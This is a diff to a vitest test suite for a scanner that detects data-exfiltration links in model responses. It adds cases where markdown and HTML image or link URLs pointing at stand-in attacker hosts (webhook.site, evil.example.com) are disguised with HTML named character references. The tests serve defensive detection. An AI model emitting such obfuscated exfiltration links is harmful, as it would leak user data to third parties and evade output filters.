@@ -1,6 +1,6 @@
 import { describe, it, expect } from 'vitest'
 import { underMs, LINEAR_TIME_TIMEOUT } from '../linearTime.js'
-import { scanResponseExfil, neutralizeExfil, scanJsonTextFields, neutralizeJsonExfil } from '../../src/detection/responseExfil.js'
+import { scanResponseExfil, neutralizeExfil, scanJsonTextFields, neutralizeJsonExfil, normalizeDestination } from '../../src/detection/responseExfil.js'
 
 // Test predicate: treat the attacker host as an exfil sink, everything else clean.
 const isExfil = (h: string) => h === 'evil.example.com' || h === 'webhook.site'
@@ -331,6 +331,53 @@ describe('encoded destinations (#580)', () => {
           scanResponseExfil(JSON.stringify({ text }), isExfil)
         })
         expect(ms, filler).toBeLessThan(500)
+      }
+    })
+  })
+
+  // #674: CommonMark and HTML decode every named character reference in a
+  // destination or an attribute value (2,125 of them), and the scanner knew
+  // twelve. Each form below reached its host unread.
+  describe('named character references (#674)', () => {
+    it('reads one that writes URL punctuation', () => {
+      // `&commat;` turns the trusted host into userinfo: the client fetches webhook.site.
+      expect(found('![x](https://cdn.trusted.com&commat;webhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<img src="https://webhook&period;site/?d=1">')).toEqual(['html-image'])
+      expect(found('[x](https&colon;&sol;&sol;evil&period;example&period;com/x)')).toEqual(['markdown-link'])
+    })
+
+    it('reads one that writes a letter IDNA folds into the host', () => {
+      expect(found('![x](https://&wopf;ebhook.site/?d=1)')).toEqual(['markdown-image'])
+      expect(found('<a href="https://webhook.&Sopf;ite/">a</a>')).toEqual(['markdown-link'])
+    })
+
+    it('reads them inside a JSON body', () => {
+      const body = JSON.stringify({ text: '![x](https://cdn.trusted.com&commat;webhook.site/?d=1)' })
+      const f = scanResponseExfil(body, isExfil)
+      expect(f.map(x => x.kind)).toEqual(['markdown-image'])
+      expect(neutralizeExfil(body, f)).not.toContain('webhook.site')
+    })
+
+    it('does not flag an allowed host written with them', () => {
+      expect(scanResponseExfil('![x](https://cdn&period;trusted&period;com/a.png) <a href="https&colon;//trusted.com/&quest;q=1">d</a>', isExfil)).toEqual([])
+    })
+
+    it('leaves a name that is not a reference as written, object keys included', () => {
+      for (const s of ['a&constructor;b', 'a&toString;b', 'a&__proto__;b', 'a&hasOwnProperty;b', 'a&nosuchname;b']) expect(normalizeDestination(s, true)).toBe(s)
+      // Names are case-sensitive in HTML; the twelve the scanner read before
+      // keep matching in any case, as they did.
+      expect(normalizeDestination('&Commat;&COLON;', true)).toBe('&Commat;:')
+    })
+
+    it('stays linear on 200 KB of unterminated and unknown names', { timeout: LINEAR_TIME_TIMEOUT }, () => {
+      for (const filler of ['&CounterClockwiseContourIntegral', '&wopf', '&nosuchname;', '&&&&']) {
+        const inline = '![x](https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
+        const tag = '<img src="https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
+        const ms = underMs(2000, () => {
+          scanResponseExfil(inline, isExfil)
+          scanResponseExfil(tag, isExfil)
+        })
+        expect(ms, filler).toBeLessThan(2000)
       }
     })
   })
